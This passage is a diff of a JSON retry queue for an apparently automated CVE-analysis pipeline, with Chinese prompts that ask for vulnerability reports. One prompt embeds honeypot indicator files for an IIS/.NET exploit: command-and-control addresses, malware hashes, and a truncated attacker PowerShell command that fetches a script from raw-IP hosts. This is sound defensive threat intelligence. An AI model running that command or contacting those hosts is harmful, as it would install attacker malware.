@@ -10,7 +10,7 @@
     "last_error": "API返回空结果",
     "created_at": 1796900437.0077932,
     "last_attempt": 1797426082.8738918,
-    "next_attempt": 1797426079.572162,
+    "next_attempt": 1797457037.2309167,
     "metadata": {},
     "task_id": "task_CVE-2026-142748_1796900437",
     "required_result_fields": [
@@ -39,7 +39,7 @@
     "last_error": "API返回空结果",
     "created_at": 1796900450.8616798,
     "last_attempt": 1797426087.878534,
-    "next_attempt": 1797426085.5502083,
+    "next_attempt": 1797457084.874429,
     "metadata": {},
     "task_id": "task_CVE-2026-1357_1796900450",
     "required_result_fields": [
@@ -68,7 +68,7 @@
     "last_error": "API返回空结果",
     "created_at": 1796900456.915409,
     "last_attempt": 1797426092.8887384,
-    "next_attempt": 1797426091.2066865,
+    "next_attempt": 1797457058.1704936,
     "metadata": {},
     "task_id": "task_CVE-2026-1581_1796900456",
     "required_result_fields": [
@@ -97,7 +97,7 @@
     "last_error": "API返回空结果",
     "created_at": 1796900463.6944025,
     "last_attempt": 1797426082.873088,
-    "next_attempt": 1797426080.6898086,
+    "next_attempt": 1797457083.7620208,
     "metadata": {},
     "task_id": "task_CVE-2026-131530_1796900463",
     "required_result_fields": [
@@ -126,7 +126,7 @@
     "last_error": "API返回空结果",
     "created_at": 1796965261.2604382,
     "last_attempt": 1797426052.3487475,
-    "next_attempt": 1797426146.6186225,
+    "next_attempt": 1797456973.2862232,
     "metadata": {},
     "task_id": "task_CVE-2026-32475_1796965261",
     "required_result_fields": [
@@ -155,7 +155,7 @@
     "last_error": "API返回空结果",
     "created_at": 1796965276.7520452,
     "last_attempt": 1797426087.879387,
-    "next_attempt": 1797426084.8198855,
+    "next_attempt": 1797457080.7654092,
     "metadata": {},
     "task_id": "task_CVE-2026-140097_1796965276",
     "required_result_fields": [
@@ -184,7 +184,7 @@
     "last_error": "API返回空结果",
     "created_at": 1796965292.2544968,
     "last_attempt": 1797426042.3382049,
-    "next_attempt": 1797426110.1107485,
+    "next_attempt": 1797456997.3106754,
     "metadata": {},
     "task_id": "task_CVE-2026-109113_1796965292",
     "required_result_fields": [
@@ -213,7 +213,7 @@
     "last_error": "API返回空结果",
     "created_at": 1797025690.11528,
     "last_attempt": 1797426052.3495522,
-    "next_attempt": 1797426146.0515447,
+    "next_attempt": 1797456997.5404954,
     "metadata": {},
     "task_id": "task_CVE-2026-105519_1797025690",
     "required_result_fields": [
@@ -242,7 +242,7 @@
     "last_error": "API返回空结果",
     "created_at": 1797132934.2752283,
     "last_attempt": 1797426057.3630502,
-    "next_attempt": 1797426147.503346,
+    "next_attempt": 1797456993.1934884,
     "metadata": {},
     "task_id": "task_CVE-2026-69414_1797132934",
     "required_result_fields": [
@@ -271,7 +271,7 @@
     "last_error": "API返回空结果",
     "created_at": 1797132939.9432437,
     "last_attempt": 1797426047.3433697,
-    "next_attempt": 1797426118.4913254,
+    "next_attempt": 1797456974.0559168,
     "metadata": {},
     "task_id": "task_CVE-2026-50656_1797132939",
     "required_result_fields": [
@@ -300,7 +300,7 @@
     "last_error": "API返回空结果",
     "created_at": 1797187297.864949,
     "last_attempt": 1797426052.3534896,
-    "next_attempt": 1797426134.099046,
+    "next_attempt": 1797456969.7294014,
     "metadata": {},
     "task_id": "task_CVE-2026-145705_1797187297",
     "required_result_fields": [
@@ -329,7 +329,7 @@
     "last_error": "API返回空结果",
     "created_at": 1797187310.6723208,
     "last_attempt": 1797426052.3543167,
-    "next_attempt": 1797426132.204335,
+    "next_attempt": 1797457000.9290838,
     "metadata": {},
     "task_id": "task_CVE-2026-98260_1797187310",
     "required_result_fields": [
@@ -358,7 +358,7 @@
     "last_error": "API返回空结果",
     "created_at": 1797187316.573734,
     "last_attempt": 1797426052.358212,
-    "next_attempt": 1797426118.80637,
+    "next_attempt": 1797457000.661401,
     "metadata": {},
     "task_id": "task_CVE-2026-43499_1797187316",
     "required_result_fields": [
@@ -387,7 +387,7 @@
     "last_error": "API返回空结果",
     "created_at": 1797187321.1421876,
     "last_attempt": 1797426057.363875,
-    "next_attempt": 1797426131.9050007,
+    "next_attempt": 1797457001.0877094,
     "metadata": {},
     "task_id": "task_CVE-2026-99491_1797187321",
     "required_result_fields": [
@@ -416,7 +416,7 @@
     "last_error": "API返回空结果",
     "created_at": 1797187325.9022322,
     "last_attempt": 1797426047.3434389,
-    "next_attempt": 1797426137.6065705,
+    "next_attempt": 1797456973.4804704,
     "metadata": {},
     "task_id": "task_CVE-2026-21155_1797187325",
     "required_result_fields": [
@@ -445,7 +445,7 @@
     "last_error": "API返回空结果",
     "created_at": 1797236698.5943708,
     "last_attempt": 1797426067.05321,
-    "next_attempt": 1797426149.5277734,
+    "next_attempt": 1797456983.3456914,
     "metadata": {},
     "task_id": "task_CVE-2026-148833_1797236698",
     "required_result_fields": [
@@ -474,7 +474,7 @@
     "last_error": "API返回空结果",
     "created_at": 1797236704.3298237,
     "last_attempt": 1797426077.8648405,
-    "next_attempt": 1797426168.9625583,
+    "next_attempt": 1797456999.2004323,
     "metadata": {},
     "task_id": "task_CVE-2026-151154_1797236704",
     "required_result_fields": [
@@ -503,7 +503,7 @@
     "last_error": "API返回空结果",
     "created_at": 1797385658.297053,
     "last_attempt": 1797426087.8835273,
-    "next_attempt": 1797426164.0930336,
+    "next_attempt": 1797456991.7093804,
     "metadata": {},
     "task_id": "task_CVE-2026-111182_1797385658",
     "required_result_fields": [
@@ -532,7 +532,7 @@
     "last_error": "API返回空结果",
     "created_at": 1797426022.3224642,
     "last_attempt": 1797426062.3682249,
-    "next_attempt": 1797426100.398068,
+    "next_attempt": 1797456940.579358,
     "metadata": {},
     "task_id": "task_CVE-2026-127507_1797426022",
     "required_result_fields": [
@@ -561,7 +561,7 @@
     "last_error": "API返回空结果",
     "created_at": 1797426067.0499804,
     "last_attempt": 1797426092.8896756,
-    "next_attempt": 1797426114.3640375,
+    "next_attempt": 1797456923.8301573,
     "metadata": {},
     "task_id": "task_CVE-2025-59287_1797426067",
     "required_result_fields": [
@@ -590,7 +590,7 @@
     "last_error": "API返回空结果",
     "created_at": 1797426072.8611126,
     "last_attempt": 1797426087.8842795,
-    "next_attempt": 1797426110.2914076,
+    "next_attempt": 1797456926.8897169,
     "metadata": {},
     "task_id": "task_CVE-2026-83529_1797426072",
     "required_result_fields": [
@@ -611,17 +611,46 @@
   {
     "cve_id": "CVE-2026-125690",
     "prompt": "\n      请根据以下漏洞信息、搜索结果和漏洞利用代码，生成一份详细的漏洞分析报告，包含有效性分析、投毒风险分析、利用方式、代码分析等内容。请注意以下几点：\n\n    **信息来源：**\n\n    *   **漏洞库信息：**\n        ```\n        {\"cve_id\": \"CVE-2026-125690\", \"sources\": [\"OSCS\"], \"descriptions\": [\"\\u6807\\u9898: TeamViewer \\u5ba2\\u6237\\u7aef\\u8fdc\\u7a0b\\u4ee3\\u7801\\u6267\\u884c\\u6f0f\\u6d1e\"], \"published_date\": null, \"last_modified_date\": null, \"cvss_score\": null, \"severity\": null, \"references\": []}\n        ```\n    *   **搜索引擎结果：**\n        ```\n        \n            ## 以下内容是基于此漏洞的搜索结果:\n                [webpage 0 begin] [title] CVE-2026-125690: TeamViewer Remote Remote Code Execution - PoC Exploit & Fix | TheHackerWire\n [description] 1 week ago - Exploit PoC Code Public PoC Available 5 sources\n [link] /go/v1/AdT7rA_mmsE7ayKLjAFtOuSGwCBWw9iPPAITSv-ZgASBzc7_aSs6eq4DnshhvawSkWbP2iwufmYlBgZ6EX585fFiWoNkybRLXHSSJYirhP2kcmZY5bLfRu26A06mh3XYqgRrcqYkl6xkZqhQ-kQmbFYwvFDhgOV9Yr1DGNJWQD_r9ZYezwvZ-gnvp3IfvY-LNTFmC_Yu8aTpEXo8UZoYW_sIO_dM8H5VmUkTNy_QCA\n [webpage 0 end]\n[webpage 1 begin] [title] 💀 Christbowel/CVE-2026-125690 — PoC exploit for CVE-2026-125690 | Sploitus\n [description] 1 week ago - The patched binary introduces the string \"Ignoring unexpected authentication result\" and four new conditional branches at the…\n [link] /go/v1/AdT7rA_mmsE7ayKLjAFtOuSGwCBWw9iPPAITSv-ZgVDdO9q53d0uzqbVpe7N1YJMKex0k1r-y2Ms6W1dhPtFXcIc_T55iipxhgdx1xoDukv-DHs7WR-4Cxz8KnUXXo3z4VSPyKkzoxb1XNkXxG9gUkIdoPw7xdOYWRlk40nMqFnFEHkFnSL9-vfsBGt5IMd_xeTgwV117FcTw531DkxNCf0AjeWbwD71HBoiUxoylNuoW9w7H3QD\n [webpage 1 end]\n[webpage 2 begin] [title] CVE-2026-125690 (Critical, public PoC): Critical RCE…\n [description] 1 week ago - Active exploitation of CVE-2026-125690 has not been confirmed. Its EPSS score was 7.4% on 2026-12-10, the estimated…\n [link] /go/v1/AdT7rA_mmsE7ayKLjAFtOuSGwCBWw9iPPAITSv-Zgmqvz-FVbErj6bzkki3A48UlG2UQT0wHdUPLdre8BzJVrsDFSjHUyDO8McFXGzRVdy_wjTyll9Z3gTv4px58j4z5YpsGG24VC5pEQDT9qqR-9FllkD_ilCPStVHyPLQAbQMFhTx0SLz1i9oFgIxgyO3rNaaBmQORgAjlaPib6QQ\n [webpage 2 end]\n[webpage 3 begin] [title] CVE-2026-125690: Critical TeamViewer RCE Vulnerability\n [description] 1 week ago - As of December 9, 2026, no publicly available CVE-2026-125690 PoC exploit code has been identified in the reviewed sources.\n [link] /go/v1/AdT7rA_mmsE7ayKLjAFtOuSGwCBWw9iPPAITSv-Zg5iiesF4zWKEs3LaqLbEyVGaoIwdpoAQj-OTBeMVwKfaelRL8g1a9cisbLgnX5XJ0KtFHY6aZXKVT4OifbiS1syd97bxIyM-2_Oldy_KbW3uFs7bOZcWqddW92BHAOonFb3w73E7UBNgBK8HZBI7Yfe5FpBT8Hm4xeSp84yZBmmS3D2DDMV2xMxQ-_ZmYf9eCgw3YQbAlTqyB7NoUlgJ4mrer9r4pWitWaQLLBiSbScluf2r0EHSGhWEfoh0yjAmTKCwuuDpi_CgnHgvQWVeLTMmc6wN\n [webpage 3 end]\n[webpage 4 begin] [title] CVE-2026-125690: TeamViewer code execution in remote clients\n [description] 1 week ago - Public exploit code 5 Establishes: Public exploit code exists (Exploit-DB, Metasploit, Nuclei and GitHub).\n [link] /go/v1/AdT7rA_mmsE7ayKLjAFtOuSGwCBWw9iPPAITSv-ZhH2kupSy1lhbQm9TLR1ygjg2HiWcgv08lEHFkMz1IJC6CRmnyhvqLhqUF1al8wXxm5SB7PSHHG-STliVyAUSiaECHsh7P2iZFIDpReloAByIPuN1eIwi7DQw0PWvDTs55B-FyKVy9RccS40d_3jZ_pT-Hg4\n [webpage 4 end]\n\n            \n        ```\n    *   **漏洞利用代码：**\n        ```\n        /tmp/1492508298398753e9fec21838ade1bc/LICENSE\n---\n\n                                 Apache License\n                           Version 2.0, January 2004\n                        http://www.apache.org/licenses/\n\n   TERMS AND CONDITIONS FOR USE, REPRODUCTION, AND DISTRIBUTION\n\n   1. Definitions.\n\n      \"License\" shall mean the terms and conditions for use, reproduction,\n      and distribution as defined by Sections 1 through 9 of this document.\n\n      \"Licensor\" shall mean the copyright owner or entity authorized by\n      the copyright owner that is granting the License.\n\n      \"Legal Entity\" shall mean the union of the acting entity and all\n      other entities that control, are controlled by, or are under common\n      control with that entity. For the purposes of this definition,\n      \"control\" means (i) the power, direct or indirect, to cause the\n      direction or management of such entity, whether by contract or\n      otherwise, or (ii) ownership of fifty percent (50%) or more of the\n      outstanding shares, or (iii) beneficial ownership of such entity.\n\n      \"You\" (or \"Your\") shall mean an individual or Legal Entity\n      exercising permissions granted by this License.\n\n      \"Source\" form shall mean the preferred form for making modifications,\n      including but not limited to software source code, documentation\n      source, and configuration files.\n\n      \"Object\" form shall mean any form resulting from mechanical\n      transformation or translation of a Source form, including but\n      not limited to compiled object code, generated documentation,\n      and conversions to other media types.\n\n      \"Work\" shall mean the work of authorship, whether in Source or\n      Object form, made available under the License, as indicated by a\n      copyright notice that is included in or attached to the work\n      (an example is provided in the Appendix below).\n\n      \"Derivative Works\" shall mean any work, whether in Source or Object\n      form, that is based on (or derived from) the Work and for which the\n      editorial revisions, annotations, elaborations, or other modifications\n      represent, as a whole, an original work of authorship. For the purposes\n      of this License, Derivative Works shall not include works that remain\n      separable from, or merely link (or bind by name) to the interfaces of,\n      the Work and Derivative Works thereof.\n\n      \"Contribution\" shall mean any work of authorship, including\n      the original version of the Work and any modifications or additions\n      to that Work or Derivative Works thereof, that is intentionally\n      submitted to Licensor for inclusion in the Work by the copyright owner\n      or by an individual or Legal Entity authorized to submit on behalf of\n      the copyright owner. For the purposes of this definition, \"submitted\"\n      means any form of electronic, verbal, or written communication sent\n      to the Licensor or its representatives, including but not limited to\n      communication on electronic mailing lists, source code control systems,\n      and issue tracking systems that are managed by, or on behalf of, the\n      Licensor for the purpose of discussing and improving the Work, but\n      excluding communication that is conspicuously marked or otherwise\n      designated in writing by the copyright owner as \"Not a Contribution.\"\n\n      \"Contributor\" shall mean Licensor and any individual or Legal Entity\n      on behalf of whom a Contribution has been received by Licensor and\n      subsequently incorporated within the Work.\n\n   2. Grant of Copyright License. Subject to the terms and conditions of\n      this License, each Contributor hereby grants to You a perpetual,\n      worldwide, non-exclusive, no-charge, royalty-free, irrevocable\n      copyright license to reproduce, prepare Derivative Works of,\n      publicly display, publicly perform, sublicense, and distribute the\n      Work and such Derivative Works in Source or Object form.\n\n   3. Grant of Patent License. Subject to the terms and conditions of\n      this License, each Contributor hereby grants to You a perpetual,\n      worldwide, non-exclusive, no-charge, royalty-free, irrevocable\n      (except as stated in this section) patent license to make, have made,\n      use, offer to sell, sell, import, and otherwise transfer the Work,\n      where such license applies only to those patent claims licensable\n      by such Contributor that are necessarily infringed by their\n      Contribution(s) alone or by combination of their Contribution(s)\n      with the Work to which such Contribution(s) was submitted. If You\n      institute patent litigation against any entity (including a\n      cross-claim or counterclaim in a lawsuit) alleging that the Work\n      or a Contribution incorporated within the Work constitutes direct\n      or contributory patent infringement, then any patent licenses\n      granted to You under this License for that Work shall terminate\n      as of the date such litigation is fil\n        ```\n\n    **你的角色：** 你是一名专业的网络安全分析师，擅长分析CVE漏洞信息。\n\n    **任务：**\n\n    1.  **CVE有效性：** 分析此CVE是否为真实存在的有效漏洞。请综合考虑CVE编号格式、漏洞描述的完整性、参考链接的存在、漏洞的技术细节等因素。\n    2.  **POC有效性：** 判断提供的POC代码是否有效，是否能实际利用此漏洞，并分析其有效性。\n    3.  **投毒风险：** 分析POC代码内容,判断此仓库中是否存在作者隐藏的投毒代码,分析结果使用百分比。务必不要把POC验证的后门代码判定为投毒代码。\n    4.  **利用方式：** 详细分析并总结漏洞的利用方式，包括攻击步骤、所需条件等。\n    5.  **代码分析：** 详细分析POC代码的工作原理、关键组件和执行流程。\n    6.  **排序优先级:** 搜索引擎结果 >  漏洞利用代码 > 漏洞库信息\n    7.  **输出内容:** 务必使用中文\n    8.  **markdown内容:** 务必使用markdown格式，包含以下部分：\n        - 漏洞概述\n        - 有效性分析\n        - 投毒风险分析\n        - 利用方式\n        - 代码分析\n    **输出格式：**  你**必须**严格按照以下 **JSON** 格式输出，**不要包含任何额外的文字、说明或前缀/后缀**。JSON中的**所有键和字符串类型的值必须使用双引号**。请务必对特殊字符进行转义。\n\n    **示例JSON:**```json\n    {\n        \"name\": \"CVE-2023-12345-ExampleApp-SQL注入\",\n        \"type\": \"SQL注入\",\n        \"app\": \"ExampleApp\", \n        \"risk\": \"高危，可能导致数据泄露和远程代码执行\",\n        \"version\": \"<= 1.0\",\n        \"condition\": \"需要网络访问和数据库端口开放\",\n        \"poc_available\": \"是\",\n        \"poison\": \"90%\",\n        \"cve_valid\": \"是\",\n        \"markdown\": \"# 漏洞概述\n\n该漏洞存在于ExampleApp的登录模块,攻击者可以通过构造恶意的SQL语句绕过身份验证...\n\n## 有效性分析\n\n根据CVE编号格式、漏洞描述的完整性、参考链接的存在等因素，该CVE是真实有效的...\n\n## 投毒风险分析\n\n该仓库存在较高的投毒风险，主要原因是...\n\n## 利用方式\n\n1.  攻击者需要网络访问权限\n2.  构造恶意的SQL语句\n3.  发送到目标系统\n4.  绕过身份验证，获取系统访问权限\n\n## 代码分析\n\n主要代码组件包括：\n- `exploit.py`: 主漏洞利用脚本\n- `payloads.py`: 包含各种SQL注入payload\n- `utils.py`: 辅助工具函数\n\n代码执行流程：\n1.  连接到目标数据库\n2.  构造恶意SQL语句\n3.  发送到目标系统\n4.  解析响应，获取敏感信息\n\",\n        \"repo_name\": \"example/repo\",\n        \"repo_url\": \"https://github.com/example/repo\",\n        \"cve_url\": \"https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2023-12345\"\n    }\n        ",
+    "retry_count": 1,
+    "max_retries": 5,
+    "priority": 2,
+    "status": "pending",
+    "error_type": "client_error",
+    "last_error": "API返回空结果",
+    "created_at": 1797426093.1687853,
+    "last_attempt": 1797456915.2211862,
+    "next_attempt": 1797456925.3878233,
+    "metadata": {},
+    "task_id": "task_CVE-2026-125690_1797426093",
+    "required_result_fields": [
+      "poc_available",
+      "condition",
+      "fix",
+      "risk_level",
+      "summary",
+      "attack_vector",
+      "affected_component",
+      "poison",
+      "markdown",
+      "repo_name",
+      "repo_url",
+      "cve_url"
+    ]
+  },
+  {
+    "cve_id": "CVE-2026-142748",
+    "prompt": "\n      请根据以下漏洞信息、搜索结果和漏洞利用代码，生成一份详细的漏洞分析报告，包含有效性分析、投毒风险分析、利用方式、代码分析等内容。请注意以下几点：\n\n    **信息来源：**\n\n    *   **漏洞库信息：**\n        ```\n        {\"cve_id\": \"CVE-2026-142748\", \"sources\": [\"NVD\", \"CISA\", \"OSCS\"], \"descriptions\": [\"Improper control of generation of code ('code injection') in .NET Framework allows an unauthorized attacker to execute code over a network.\", \"\\u6807\\u9898: Microsoft .NET Framework ASP.NET \\u8fd0\\u884c\\u65f6\\u7f16\\u8bd1\\u7ba1\\u7ebf\\u8fdc\\u7a0b\\u4ee3\\u7801\\u6267\\u884c\\u6f0f\\u6d1e\"], \"published_date\": \"2026-12-08T18:23:30.160\", \"last_modified_date\": \"2026-12-15T13:00:53.737\", \"cvss_score\": 9.8, \"severity\": \"CRITICAL\", \"references\": [\"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"m\", \"s\", \"r\", \"c\", \".\", \"m\", \"i\", \"c\", \"r\", \"o\", \"s\", \"o\", \"f\", \"t\", \".\", \"c\", \"o\", \"m\", \"/\", \"u\", \"p\", \"d\", \"a\", \"t\", \"e\", \"-\", \"g\", \"u\", \"i\", \"d\", \"e\", \"/\", \"v\", \"u\", \"l\", \"n\", \"e\", \"r\", \"a\", \"b\", \"i\", \"l\", \"i\", \"t\", \"y\", \"/\", \"C\", \"V\", \"E\", \"-\", \"2\", \"0\", \"2\", \"6\", \"-\", \"1\", \"4\", \"2\", \"7\", \"4\", \"8\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"n\", \"e\", \"m\", \"e\", \"s\", \"i\", \"i\", \"s\", \".\", \"o\", \"r\", \"g\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"w\", \"w\", \"w\", \".\", \"a\", \"i\", \"k\", \"i\", \"d\", \"o\", \".\", \"d\", \"e\", \"v\", \"/\", \"b\", \"l\", \"o\", \"g\", \"/\", \"n\", \"e\", \"m\", \"e\", \"s\", \"i\", \"i\", \"s\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"w\", \"w\", \"w\", \".\", \"h\", \"u\", \"n\", \"t\", \"r\", \"e\", \"s\", \"s\", \".\", \"c\", \"o\", \"m\", \"/\", \"b\", \"l\", \"o\", \"g\", \"/\", \"n\", \"e\", \"m\", \"e\", \"s\", \"i\", \"i\", \"s\", \"-\", \"e\", \"x\", \"p\", \"l\", \"o\", \"i\", \"t\", \"a\", \"t\", \"i\", \"o\", \"n\", \"-\", \"i\", \"i\", \"s\", \"-\", \"a\", \"s\", \"p\", \"n\", \"e\", \"t\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"w\", \"w\", \"w\", \".\", \"s\", \"l\", \"c\", \"y\", \"b\", \"e\", \"r\", \".\", \"i\", \"o\", \"/\", \"r\", \"e\", \"s\", \"e\", \"a\", \"r\", \"c\", \"h\", \"/\", \"n\", \"e\", \"m\", \"e\", \"s\", \"i\", \"i\", \"s\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"c\", \"e\", \"r\", \"t\", \"-\", \"p\", \"o\", \"r\", \"t\", \"a\", \"l\", \".\", \"s\", \"i\", \"e\", \"m\", \"e\", \"n\", \"s\", \".\", \"c\", \"o\", \"m\", \"/\", \"p\", \"r\", \"o\", \"d\", \"u\", \"c\", \"t\", \"c\", \"e\", \"r\", \"t\", \"/\", \"h\", \"t\", \"m\", \"l\", \"/\", \"s\", \"s\", \"a\", \"-\", \"4\", \"7\", \"6\", \"6\", \"4\", \"5\", \".\", \"h\", \"t\", \"m\", \"l\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"c\", \"e\", \"r\", \"t\", \"-\", \"p\", \"o\", \"r\", \"t\", \"a\", \"l\", \".\", \"s\", \"i\", \"e\", \"m\", \"e\", \"n\", \"s\", \".\", \"c\", \"o\", \"m\", \"/\", \"p\", \"r\", \"o\", \"d\", \"u\", \"c\", \"t\", \"c\", \"e\", \"r\", \"t\", \"/\", \"h\", \"t\", \"m\", \"l\", \"/\", \"s\", \"s\", \"a\", \"-\", \"7\", \"7\", \"4\", \"0\", \"7\", \"0\", \".\", \"h\", \"t\", \"m\", \"l\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"w\", \"w\", \"w\", \".\", \"c\", \"i\", \"s\", \"a\", \".\", \"g\", \"o\", \"v\", \"/\", \"k\", \"n\", \"o\", \"w\", \"n\", \"-\", \"e\", \"x\", \"p\", \"l\", \"o\", \"i\", \"t\", \"e\", \"d\", \"-\", \"v\", \"u\", \"l\", \"n\", \"e\", \"r\", \"a\", \"b\", \"i\", \"l\", \"i\", \"t\", \"i\", \"e\", \"s\", \"-\", \"c\", \"a\", \"t\", \"a\", \"l\", \"o\", \"g\", \"?\", \"f\", \"i\", \"e\", \"l\", \"d\", \"_\", \"c\", \"v\", \"e\", \"=\", \"C\", \"V\", \"E\", \"-\", \"2\", \"0\", \"2\", \"6\", \"-\", \"1\", \"4\", \"2\", \"7\", \"4\", \"8\"]}\n        ```\n    *   **搜索引擎结果：**\n        ```\n        \n            ## 以下内容是基于此漏洞的搜索结果:\n                [webpage 0 begin] [title] GitHub - dinosn/CVE-2026-142748: PoC for CVE-2026-142748 ...\n [description] Status (2026-12-11) Microsoft: \"Exploited: Yes\" when it published the advisory; on 9 December 2026 it reported \"reliable evidence of observed attacks\" (MSRC, revision 2.1 of the advisory). CISA lists the CVE in its Known Exploited Vulnerabilities catalogue since 2026-12-09, with a due date of 2026-12-12 and \"Known\" ransomware campaign use.\n [link] https://github.com/dinosn/CVE-2026-142748\n [webpage 0 end]\n[webpage 1 begin] [title] GitHub - cleverg0d/NemesIIS-CVE-2026-142748: Interactive PoC ...\n [description] Dec 9, 2026 · Interactive PoC for IIS (CVE-2026-142748). Contribute to cleverg0d/NemesIIS-CVE-2026-142748 development by creating an account on GitHub.\n [link] https://github.com/cleverg0d/NemesIIS-CVE-2026-142748\n [webpage 1 end]\n[webpage 2 begin] [title] Microsoft .net Framework 3.5 — PoC exploit for CVE-2026 ...\n [description] Dec 8, 2026 · Code injection in .NET Framework allows an unauthorized attacker to execute code over a network. (CVE-2026-142748)\n [link] https://sploitus.com/exploit?id=CVE-2026-142748\n [webpage 2 end]\n[webpage 3 begin] [title] NemesIIS (CVE-2026-142748): Validating a Public .NET RCE ...\n [description] 3 days ago · NemesIIS (CVE-2026-142748): Exploit Reproduction, Patch Analysis, and Detection Validation Microsoft patched a critical remote code execution (RCE) vulnerability in ASP.NET on .NET Framework on December 8, 2026.\n [link] https://gist.github.com/Blevene/0a1b2c762339ecca1bd0c0d13e7eba20\n [webpage 3 end]\n[webpage 4 begin] [title] CVE-2026-142748 | Vulnerability database | Wazuh.com\n [description] Dec 8, 2026 · Improper control of generation of code ('code injection') in .NET Framework allows an unauthorized attacker to execute code over a network.\n [link] https://cti.wazuh.com/vulnerabilities/cves/CVE-2026-142748\n [webpage 4 end]\n\n            \n        ```\n    *   **漏洞利用代码：**\n        ```\n        /tmp/8021f922dd16408e9ae64f65cdb30f92/README.md\n---\n# NemesIIS indicators\n\nIndicators for **NemesIIS (CVE-2026-142748)**, the IIS / ASP.NET remote code execution flaw, collected from a\nlow-interaction honeypot that imitates an unpatched IIS server. Nothing sent to the honeypot is ever executed.\nUpdated automatically. Last update: **2026-12-16**.\n\n| File | What it holds |\n|---|---|\n| `ips.txt` | 128 addresses seen sending the exploit (one per line) |\n| `ips.csv` | the same, with first/last seen, request counts, user agents and source; also 0 addresses reported publicly by others (the source is named) |\n| `hashes.txt`, `hashes.csv` | 85 files the exploit delivered: SHA-256, file name, type, download URL, VirusTotal and sandbox links |\n| `urls.txt` | download URLs used by the droppers (query strings removed) |\n| `network.txt`, `network.csv` | addresses found inside the delivered files (URLs, mining pools) or seen in a sandbox run (domains, IPs). Each row names the file it came from and whether it is a string in the file or a sandbox observation |\n| `commands.txt`, `commands.csv` | command lines attackers ran through the exploit after it worked (what the honeypot saw; nothing was executed): category, how often, from how many addresses, and whether our reply was fixed (canned) or written by a model (llm). Random temp file ids, query strings and our own address are removed |\n| `secrets_targeted.txt`, `secrets_targeted.csv` | files and folders attackers' commands look for to steal secrets (cloud keys, web.config, .env files, git and package tokens, unattended-install files, shell history), grouped by kind with how often they were asked for. Useful as a list of paths to watch for reads, or to place decoys on |\n| `secrets_probed.csv` | web paths requested because they usually hold secrets (`.env`, `*.ini`, `*.config`, cloud credential files for AWS/Azure/Google, keys, tokens). Rebuilt from the logs on every update, so a new path appears as soon as it is seen |\n| `c2.csv`, `c2.txt` | 4 command-and-control endpoints (host:port) that an analyst recovered from the code of a delivered file by static analysis (decompiling it; the file was never run and the address never contacted). `c2.csv` gives the address, port, the file's SHA-256, a short analyst label, the day the file was first captured and the method. A label describes what the file does; it is not an attribution. Sandbox-read configurations are in `network.csv` instead |\n| `user_agents.txt` | exploit tool user agents |\n| `markers.txt` | request and response strings the exploit uses, and the WinSxS builds it sweeps |\n| `iocs.json` | everything above in one file |\n\n## Read this before blocking\n\n- Many source addresses are **other people's compromised servers**, not the attacker's own. Expect them to change\n  hands. Use them for detection and short-lived blocks, not as permanent evidence against an owner.\n- A row with kind `assessment` is a tool that declared an authorised assessment in its User-Agent.\n- Rows in `network.csv` marked \"strings in the file\" were found inside a program and can include addresses that\n  are only compiled in; \"sandbox run\" rows are what a run actually contacted (kept only for runs scored 7+ or with an\n  identified family); \"extracted configuration\" rows are C2 or pool addresses tria.ge read out of the malware's own\n  config, the most reliable kind. Check before blocking.\n- Download URLs point at attacker infrastructure or abused cloud storage. Do not open them on a machine you care about.\n- Hashes are of malware. Handle files in an isolated environment.\n\nObserved by an unpatched-IIS honeypot. Provided as is. Released under CC0 1.0: use freely.\n\n\n---\n/tmp/8021f922dd16408e9ae64f65cdb30f92/c2.csv\n---\nvalue,ip,port,sha256,family_or_label,first_seen,method\n146.88.26.114:80,146.88.26.114,80,4a9a55ad0ab9e5332fda9a28f118039b7379a778408b69d57281d2f08ccdab6a,NemPoller loader (boot.ps1),2026-12-16,analyst-script-review\n146.88.26.87:80,146.88.26.87,80,2039e37c0f06591c67496482050983c19ca62b7004c17df45b7bb0e87825532f,NemPoller 13.67 poller (libp2p bootstrap),2026-12-16,analyst-script-review\n160.119.71.127:18129,160.119.71.127,18129,d6848042892bee0594253d37e57cc15dc7c82f42420f57492bf7c082cb58a060,Go DDoS bot,2026-12-15,analyst-ghidra\n212.129.4.209:443,212.129.4.209,443,4a9a55ad0ab9e5332fda9a28f118039b7379a778408b69d57281d2f08ccdab6a,NemPoller loader (boot.ps1),2026-12-16,analyst-script-review\n\n\n---\n/tmp/8021f922dd16408e9ae64f65cdb30f92/c2.txt\n---\n146.88.26.114:80\n146.88.26.87:80\n160.119.71.127:18129\n212.129.4.209:443\n\n\n---\n/tmp/8021f922dd16408e9ae64f65cdb30f92/commands.csv\n---\ncommand,category,times_seen,distinct_sources,first_seen,last_seen,answered_by\n\"\"\"powershell -NoP -W H -ExecutionPolicy Bypass -c \"\"$d='C:\\ProgramData\\WinMs';$null=New-Item -ItemType Directory -Force $d;if(-not(Test-Path $d)){$d=$env:TEMP+'\\W'};$p=$d+'\\h.ps1';$t=$null;foreach($u in @('http://108.181.168.179:80/a714b060f.aspx','http://123.206.75.52:80/ac8cfa1bd.aspx')){try{$b=(New-Obj\n        ```\n\n    **你的角色：** 你是一名专业的网络安全分析师，擅长分析CVE漏洞信息。\n\n    **任务：**\n\n    1.  **CVE有效性：** 分析此CVE是否为真实存在的有效漏洞。请综合考虑CVE编号格式、漏洞描述的完整性、参考链接的存在、漏洞的技术细节等因素。\n    2.  **POC有效性：** 判断提供的POC代码是否有效，是否能实际利用此漏洞，并分析其有效性。\n    3.  **投毒风险：** 分析POC代码内容,判断此仓库中是否存在作者隐藏的投毒代码,分析结果使用百分比。务必不要把POC验证的后门代码判定为投毒代码。\n    4.  **利用方式：** 详细分析并总结漏洞的利用方式，包括攻击步骤、所需条件等。\n    5.  **代码分析：** 详细分析POC代码的工作原理、关键组件和执行流程。\n    6.  **排序优先级:** 搜索引擎结果 >  漏洞利用代码 > 漏洞库信息\n    7.  **输出内容:** 务必使用中文\n    8.  **markdown内容:** 务必使用markdown格式，包含以下部分：\n        